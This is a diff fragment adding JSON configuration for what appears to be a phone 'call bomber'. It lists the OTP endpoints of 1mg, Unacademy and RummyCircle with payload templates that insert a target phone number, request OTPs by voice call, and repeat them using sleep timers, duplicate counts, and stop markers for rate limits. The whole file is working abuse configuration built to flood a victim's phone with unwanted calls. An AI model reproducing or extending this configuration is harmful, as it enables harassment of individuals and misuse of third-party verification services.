@@ -1,0 +1,70 @@
+                "url":"https://www.1mg.com/auth_api/v6/create_token",
+                "method":"POST",
+                "data":{
+                    "number": "{}",
+                    "email": "",
+                    "is_corporate_user": false,
+                    "otp_on_call": true,
+                    "signup_source": ""
+                },
+                "modifier_map":{"data":"number"},
+                "identifier":"is_success\":true",
+                "sleep_time":30,
+                "stop_identifier":"Max limit reached"
+            },
+            "CALL:Unacademy":{
+                "url":"https://unacademy.com/api/v3/user/user_check/?enable-email=true",
+                "method":"POST",
+                "data":{
+                    "phone":"{}",
+                    "country_code":"IN",
+                    "otp_type":2,
+                    "email":"",
+                    "send_otp":true,
+                    "is_un_teach_user":false
+                },
+                "initiator":{
+                    "url":"https://unacademy.com/api/v3/user/user_check/?enable-email=true",
+                    "method":"POST",
+                    "data":{
+                        "phone":"{}",
+                        "country_code":"IN",
+                        "otp_type":1,
+                        "email":"",
+                        "send_otp":true,
+                        "is_un_teach_user":false
+                    },
+                    "modifier_map":{"data":"phone"}
+                },
+                "modifier_map":{"data":"phone"},
+                "identifier":"Call has been initiated",
+                "sleep_time":60
+            },
+            "CALL:RummyCircle":{
+                "method":"POST",
+                "url":"https://www.rummycircle.com/api/fl/account/v1/sendOtp",
+                "initiator":{
+                    "url":"https://www.rummycircle.com/api/fl/auth/v3/getOtp",
+                    "method":"POST",
+                    "data":{
+                        "mobile": "{}",
+                        "deviceName": "",
+                        "refCode": "",
+                        "isPlaycircle": false
+                    },
+                    "modifier_map":{"data":"mobile"}
+                },
+                "data":{
+                    "otpOnCall": true,
+                    "otpType": 8,
+                    "transactionId": "{self.init_result['data']['otpTransactionId']}",
+                    "mobile": "{}"
+                },
+                "modifier_map":{"data":"mobile", "data:" : {"transactionId":"int"}},
+                "identifier":"transactionId",
+                "sleep_time":30,
+                "init_sleep":30,
+                "duplicate":5
+            }
+    }
+}
